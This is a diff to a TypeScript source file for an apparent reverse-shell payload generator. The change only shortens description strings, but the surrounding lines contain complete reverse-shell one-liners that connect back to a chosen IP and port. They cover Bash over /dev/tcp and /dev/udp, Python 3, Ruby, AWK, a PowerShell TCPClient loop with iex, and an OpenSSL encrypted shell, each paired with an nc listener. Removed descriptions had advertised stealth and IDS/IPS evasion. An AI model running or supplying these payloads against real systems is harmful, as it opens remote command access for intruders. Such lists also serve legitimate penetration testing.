@@ -80,7 +80,7 @@ const PAYLOADS: ShellPayload[] = [
         id: "bash-tcp",
         name: "Bash TCP",
         category: "linux",
-        description: "Shell reversa clásica usando /dev/tcp de Bash",
+        description: "Usa /dev/tcp",
         generate: (ip, port) => `bash -i >& /dev/tcp/${ip}/${port} 0>&1`,
         listener: (port) => `nc -lvnp ${port}`,
         notes: "Requiere que /dev/tcp esté habilitado en bash (no funciona en sh)",
@@ -89,7 +89,7 @@ const PAYLOADS: ShellPayload[] = [
         id: "bash-udp",
         name: "Bash UDP",
         category: "linux",
-        description: "Shell reversa por UDP usando Bash",
+        description: "Usa /dev/udp",
         generate: (ip, port) => `bash -i >& /dev/udp/${ip}/${port} 0>&1`,
         listener: (port) => `nc -ulvnp ${port}`,
     },
@@ -131,7 +131,7 @@ const PAYLOADS: ShellPayload[] = [
         id: "python3",
         name: "Python 3",
         category: "linux",
-        description: "Shell reversa interactiva en Python 3",
+        description: "Interactiva",
         generate: (ip, port) =>
             `python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("${ip}",${port}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/bash","-i"])'`,
         listener: (port) => `nc -lvnp ${port}`,
@@ -158,7 +158,7 @@ const PAYLOADS: ShellPayload[] = [
         id: "ruby",
         name: "Ruby",
         category: "linux",
-        description: "Shell reversa en Ruby",
+        description: "Con la biblioteca socket",
         generate: (ip, port) =>
             `ruby -rsocket -e'f=TCPSocket.open("${ip}",${port}).to_i;exec sprintf("/bin/bash -i <&%d >&%d 2>&%d",f,f,f)'`,
         listener: (port) => `nc -lvnp ${port}`,
@@ -178,7 +178,7 @@ const PAYLOADS: ShellPayload[] = [
         id: "awk",
         name: "AWK",
         category: "linux",
-        description: "Using AWK for reverse shell — unusual and stealthy",
+        description: "Poco común",
         generate: (ip, port) =>
             `awk 'BEGIN {s = "/inet/tcp/0/${ip}/${port}"; while(42) { do{ printf "shell>" |& s; s |& getline c; if(c){ while ((c |& getline) > 0) print $0 |& s; close(c); } } while(c != "exit") close(s); }}' /dev/null`,
         listener: (port) => `nc -lvnp ${port}`,
@@ -216,7 +216,7 @@ const PAYLOADS: ShellPayload[] = [
         id: "powershell",
         name: "PowerShell",
         category: "windows",
-        description: "Shell reversa clásica en PowerShell",
+        description: "En una sola línea",
         generate: (ip, port) =>
             `powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('${ip}',${port});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"`,
         listener: (port) => `nc -lvnp ${port}`,
@@ -253,7 +253,7 @@ const PAYLOADS: ShellPayload[] = [
         id: "openssl",
         name: "OpenSSL",
         category: "misc",
-        description: "Shell reversa cifrada via OpenSSL — evade IDS/IPS",
+        description: "Cifrada con OpenSSL",
         generate: (ip, port) =>
             `mkfifo /tmp/s; /bin/bash -i < /tmp/s 2>&1 | openssl s_client -quiet -connect ${ip}:${port} > /tmp/s; rm /tmp/s`,
         listener: (port) =>
